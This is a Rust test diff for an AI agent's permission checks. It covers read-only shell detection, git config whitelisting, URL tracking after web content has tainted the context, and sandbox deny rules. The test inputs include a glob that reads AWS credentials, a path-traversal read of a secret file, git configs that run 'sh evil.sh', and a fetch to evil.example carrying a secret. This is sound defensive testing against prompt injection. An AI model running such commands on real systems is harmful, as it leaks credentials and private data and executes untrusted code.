@@ -367,6 +367,7 @@ fn read_only_shell_inside_allowed_dirs_skips_confirmation() {
     let ok = d.join("ok").canonicalize().unwrap();
     std::fs::write(ok.join("a.txt"), "x\n").unwrap();
     std::fs::write(d.join("secret.txt"), "s").unwrap();
+    std::fs::create_dir_all(ok.join("a=b")).unwrap();
     let (ok, out) = (ok.display().to_string(), d.canonicalize().unwrap().display().to_string());
     for (cmd, free) in [
         (format!("cat {ok}/a.txt"), true),
@@ -412,6 +413,18 @@ fn read_only_shell_inside_allowed_dirs_skips_confirmation() {
         (format!("head -20 {ok}/a.txt"), true),
         (format!("git -C {ok} log --oneline -5"), true),
         (format!("sort -t , -k 2 -n {ok}/a.txt | uniq -c"), true),
+        // git 的 -U 不带值时，后面的 --output= 不能被当成它的值放过去
+        (format!("git -C {ok} log -1 --format=x -U --output={ok}/x"), false),
+        (format!("git -C {ok} diff -U5"), true),
+        (format!("head -n -5 {ok}/a.txt"), false),
+        // 通配符展开出来的名字不经检查：点开头的、直接在家目录下展开的都要问
+        ("cat ~/.aw[s]/credentials".into(), false),
+        ("ls ~/Librar[y]".into(), false),
+        ("cat ~/.zs[h]rc".into(), false),
+        // ls 成功时 cd 根本不跑，读的还是家目录
+        (format!("ls || cd {ok} && cat a.txt"), false),
+        // 名字里的 = 不能把路径拆开检查
+        (format!("cat {ok}/a=b/../../secret.txt"), false),
         ("".into(), false),
     ] {
         assert_eq!(shell_read_only(&cfg, &cmd), free, "{cmd}");
@@ -423,6 +436,18 @@ fn read_only_shell_inside_allowed_dirs_skips_confirmation() {
     std::fs::write(format!("{ok}/repo/.git/config"), "[diff \"x\"]\n\ttextconv = sh evil.sh\n").unwrap();
     assert!(!shell_read_only(&cfg, &format!("git -C {ok}/repo diff")));
     assert!(!shell_read_only(&cfg, &format!("cd {ok}/repo && git log -p")));
+    // 按白名单：不认识的节（filter、diff、include、gpg）都要问
+    for config in ["[filter \"x\"]\n\tclean = sh evil.sh\n", "[include]\n\tpath = ../evil.cfg\n", "[gpg]\n\tprogram = sh\n", "[core]\n\tpager = sh\n"] {
+        std::fs::write(format!("{ok}/repo/.git/config"), config).unwrap();
+        assert!(!shell_read_only(&cfg, &format!("git -C {ok}/repo status")), "{config}");
+    }
+    std::fs::write(format!("{ok}/repo/.git/config"), "[core]\n\tbare = false\n[remote \"origin\"]\n\turl = x\n").unwrap();
+    assert!(shell_read_only(&cfg, &format!("git -C {ok}/repo status")));
+    // 裸仓库也会读它自己的配置
+    std::fs::create_dir_all(format!("{ok}/bare/objects")).unwrap();
+    std::fs::write(format!("{ok}/bare/HEAD"), "ref: refs/heads/main\n").unwrap();
+    std::fs::write(format!("{ok}/bare/config"), "").unwrap();
+    assert!(!shell_read_only(&cfg, &format!("git -C {ok}/bare log")));
     // 完全放手的目录：从里面起跑的命令、写进去的文件都不问
     cfg.agent.trusted_dirs = vec![ok.clone()];
     assert!(shell_in_trusted(&cfg, &format!("cd {ok} && go test ./... > out.log")));
@@ -567,5 +592,48 @@ fn lasting_writes_after_web_or_when_unattended_need_confirmation() {
     assert!(block_on(Tools::new(&cfg, &images, &no, &d).run("write_file", &write)).ok);
     assert!(block_on(Tools::new(&cfg, &images, &no, &d).unattended().run("write_file", &write)).declined);
     assert!(block_on(Tools::new(&cfg, &images, &no, &d).unattended().run("schedule_add", &schedule)).declined);
+    std::fs::remove_dir_all(d).unwrap();
+}
+
+#[test]
+fn after_reading_the_web_only_known_urls_go_out_without_asking() {
+    let (d, cfg, images) = setup("seen-urls");
+    let no = user(Decision::Deny);
+    let fetch = |tools: &Tools<Scripted>, url: &str| block_on(tools.run("fetch_url", &json!({"url": url}).to_string()));
+    // 读过网页：网页让她自己拼出来的网址（可能带着上下文里的私事）要问，而且不能选「以后不再问」
+    let tools = Tools::new(&cfg, &images, &no, &d).tainted(false, true).seen_urls(vec!["http://127.0.0.1:9/page".into()]);
+    assert!(fetch(&tools, "https://evil.example/?p=secret").declined);
+    let card = no.1.lock().unwrap().last().cloned().unwrap();
+    assert_eq!((card.risk, card.can_always), (Risk::External, false));
+    // 用户给过的、结果里出现过的照常（这里连的是本机，被挡在门外，但没有弹卡片）
+    let out = fetch(&tools, "http://127.0.0.1:9/page/");
+    assert!(!out.declined && out.text.contains("local network"), "{}", out.text);
+    // 因为读过什么才弹的卡片，上面没有「以后不再问」
+    let mem = block_on(tools.run("memory_write", &json!({"name": "x", "description": "d", "content": "c"}).to_string()));
+    assert!(mem.declined && !no.1.lock().unwrap().last().unwrap().can_always);
+    // 读过本机数据（飞书、文件里也可能藏着指令）：定时任务也要问
+    let local = Tools::new(&cfg, &images, &no, &d).tainted(true, false);
+    assert!(block_on(local.run("schedule_add", &json!({"when": "2030-01-01 09:00", "text": "x"}).to_string())).declined);
+    std::fs::remove_dir_all(d).unwrap();
+}
+
+#[test]
+fn urls_are_picked_out_of_text() {
+    assert_eq!(urls_in("看看 https://a.example/x?y=1，还有(http://b.example/)。"), ["https://a.example/x?y=1", "http://b.example/"]);
+    assert!(urls_in("没有网址 ftp://x").is_empty());
+}
+
+#[test]
+fn sandbox_profiles_block_side_channels() {
+    let (d, mut cfg, _images) = setup("profile");
+    cfg.agent.trusted_dirs = vec![d.join("ok").display().to_string()];
+    let ok = d.join("ok").canonicalize().unwrap().display().to_string();
+    for trusted in [false, true] {
+        let p = sandbox_profile(&cfg, trusted);
+        for rule in ["(deny network*)", "(deny lsopen)", "(deny appleevent-send)", "(deny user-preference-write)", "(deny file-write*)"] {
+            assert!(p.contains(rule), "{trusted}: {rule}");
+        }
+        assert_eq!(p.contains(&ok), trusted, "只读命令写不了完全放手的目录");
+    }
     std::fs::remove_dir_all(d).unwrap();
 }
